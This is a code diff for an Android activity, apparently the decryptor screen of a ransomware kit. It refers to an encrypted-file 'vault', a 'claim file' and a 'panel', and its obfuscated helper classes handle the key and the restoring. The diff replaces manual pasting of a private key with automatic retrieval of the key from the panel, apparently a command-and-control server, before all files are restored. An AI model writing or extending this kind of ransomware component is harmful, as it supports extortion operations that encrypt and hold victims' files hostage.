@@ -10,18 +10,13 @@ import android.os.Environment;
 import android.provider.Settings;
 import android.view.Gravity;
 import android.widget.Button;
-import android.widget.EditText;
 import android.widget.LinearLayout;
 import android.widget.TextView;
 
-import java.io.ByteArrayOutputStream;
-import java.io.File;
-import java.io.FileInputStream;
-import java.nio.charset.StandardCharsets;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
 
-/** Runtime-only key entry — the private key is never bundled in this APK. */
+/** One tap: fetch the key from the panel, then restore every encrypted file. */
 public final class A1 extends Activity {
     private final ExecutorService worker = Executors.newSingleThreadExecutor();
 
@@ -32,16 +27,7 @@ public final class A1 extends Activity {
         LinearLayout root = new LinearLayout(this);
         root.setOrientation(LinearLayout.VERTICAL);
         root.setGravity(Gravity.CENTER_HORIZONTAL);
-        root.setPadding(28, 56, 28, 28);
-
-        EditText keyInput = new EditText(this);
-        keyInput.setHint("Paste private_key.pem (PKCS#8)");
-        keyInput.setMinLines(6);
-        keyInput.setTextSize(13);
-        LinearLayout.LayoutParams keyParams = new LinearLayout.LayoutParams(
-                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
-        keyParams.bottomMargin = 20;
-        root.addView(keyInput, keyParams);
+        root.setPadding(28, 64, 28, 28);
 
         Button decrypt = new Button(this);
         decrypt.setText("DECRYPT ALL FILES");
@@ -52,24 +38,27 @@ public final class A1 extends Activity {
         root.addView(grant);
 
         TextView status = new TextView(this);
-        status.setText("Key stays in memory only. Vault: " + D4.VAULT);
+        status.setText("Key is fetched from the panel automatically.");
         status.setTextColor(Color.rgb(130, 215, 170));
         status.setTextSize(14);
-        status.setPadding(0, 28, 0, 0);
+        status.setPadding(0, 32, 0, 0);
         root.addView(status);
 
         decrypt.setOnClickListener(view -> {
-            final String pem = keyInput.getText().toString().trim();
-            if (pem.isEmpty()) {
-                status.setText("Paste the private key first.");
-                return;
-            }
             decrypt.setEnabled(false);
-            status.setText("Restoring…");
+            status.setText("Fetching key…");
             worker.execute(() -> {
+                String pem = E5.a(getApplicationContext());
+                if (pem.isEmpty()) {
+                    runOnUiThread(() -> {
+                        status.setText("Panel key unavailable — check network, claim file, or root access.");
+                        decrypt.setEnabled(true);
+                    });
+                    return;
+                }
+                status.post(() -> status.setText("Restoring…"));
                 final int[] result = B2.a(pem);
                 runOnUiThread(() -> {
-                    keyInput.setText("");
                     if (result[0] < 0) {
                         status.setText("FAILED — wrong key, missing vault, or no file access.");
                     } else {
@@ -94,29 +83,7 @@ public final class A1 extends Activity {
             }
         });
 
-        String bundled = readBundledKey();
-        if (!bundled.isEmpty()) keyInput.setText(bundled);
-
         setContentView(root);
-    }
-
-    private static String readBundledKey() {
-        try {
-            File key = new File("/sdcard/Download/private_key.pem");
-            if (!key.isFile()) return "";
-            FileInputStream in = new FileInputStream(key);
-            try {
-                ByteArrayOutputStream out = new ByteArrayOutputStream();
-                byte[] buffer = new byte[16384];
-                int read;
-                while ((read = in.read(buffer)) != -1) out.write(buffer, 0, read);
-                return new String(out.toByteArray(), StandardCharsets.UTF_8).trim();
-            } finally {
-                in.close();
-            }
-        } catch (Throwable ignored) {
-            return "";
-        }
     }
 
     @Override
